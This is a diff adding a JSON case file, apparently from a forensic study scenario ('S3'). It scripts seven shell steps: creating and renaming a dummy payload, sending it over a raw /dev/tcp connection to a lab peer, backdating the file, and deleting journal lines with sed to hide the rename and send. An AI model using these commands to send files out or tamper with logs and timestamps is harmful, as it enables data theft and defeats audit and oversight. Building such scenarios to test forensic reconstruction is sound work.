@@ -1,0 +1,147 @@
+{
+  "case": "S3",
+  "base": "/home/user/bos41-study/S3",
+  "port": 18453,
+  "peer": "192.168.41.20:18453",
+  "history_path": "/home/user/bos41-study/S3/case-history",
+  "log_path": "/home/user/bos41-study/S3/case-journal.jsonl",
+  "actions": [
+    {
+      "operation": "create",
+      "object": "/home/user/bos41-study/S3/payload.txt",
+      "command": "printf 'case-three-payload\\n' > /home/user/bos41-study/S3/payload.txt && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl create /home/user/bos41-study/S3/payload.txt",
+      "concealment": false,
+      "host": "server"
+    },
+    {
+      "operation": "rename",
+      "object": "/home/user/bos41-study/S3/renamed.txt",
+      "command": "mv /home/user/bos41-study/S3/payload.txt /home/user/bos41-study/S3/renamed.txt && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl rename /home/user/bos41-study/S3/renamed.txt",
+      "concealment": false,
+      "host": "server"
+    },
+    {
+      "operation": "connect",
+      "object": "192.168.41.20:18453",
+      "command": "exec 9<>/dev/tcp/192.168.41.20/18453 && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl connect 192.168.41.20:18453",
+      "concealment": false,
+      "host": "server"
+    },
+    {
+      "operation": "send",
+      "object": "/home/user/bos41-study/S3/renamed.txt",
+      "command": "cat /home/user/bos41-study/S3/renamed.txt >&9 && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl send /home/user/bos41-study/S3/renamed.txt",
+      "concealment": false,
+      "host": "server"
+    },
+    {
+      "operation": "close_connection",
+      "object": "192.168.41.20:18453",
+      "command": "exec 9>&- && python3 /home/user/bos41-study/S3/event.py /home/user/bos41-study/S3/case-journal.jsonl close_connection 192.168.41.20:18453",
+      "concealment": false,
+      "host": "server"
+    },
+    {
+      "operation": "backdate",
+      "object": "/home/user/bos41-study/S3/renamed.txt",
+      "command": "touch -d 2020-01-02T03:04:05Z /home/user/bos41-study/S3/renamed.txt",
+      "concealment": true,
+      "host": "server"
+    },
+    {
+      "operation": "redact_log",
+      "object": "/home/user/bos41-study/S3/case-journal.jsonl",
+      "command": "sed -i '/\"operation\": \"rename\"/d; /\"operation\": \"send\"/d' /home/user/bos41-study/S3/case-journal.jsonl",
+      "concealment": true,
+      "host": "server"
+    }
+  ],
+  "order": [
+    [
+      0,
+      1
+    ],
+    [
+      0,
+      2
+    ],
+    [
+      0,
+      3
+    ],
+    [
+      0,
+      4
+    ],
+    [
+      0,
+      5
+    ],
+    [
+      0,
+      6
+    ],
+    [
+      1,
+      2
+    ],
+    [
+      1,
+      3
+    ],
+    [
+      1,
+      4
+    ],
+    [
+      1,
+      5
+    ],
+    [
+      1,
+      6
+    ],
+    [
+      2,
+      3
+    ],
+    [
+      2,
+      4
+    ],
+    [
+      2,
+      5
+    ],
+    [
+      2,
+      6
+    ],
+    [
+      3,
+      4
+    ],
+    [
+      3,
+      5
+    ],
+    [
+      3,
+      6
+    ],
+    [
+      4,
+      5
+    ],
+    [
+      4,
+      6
+    ],
+    [
+      5,
+      6
+    ]
+  ],
+  "prepared_utc": "2026-11-29T18:34:47.527409+00:00",
+  "scope": "seven main operations only; setup, helper logging, protocol handshake, Bash job-control and acquisition observations excluded"
+}
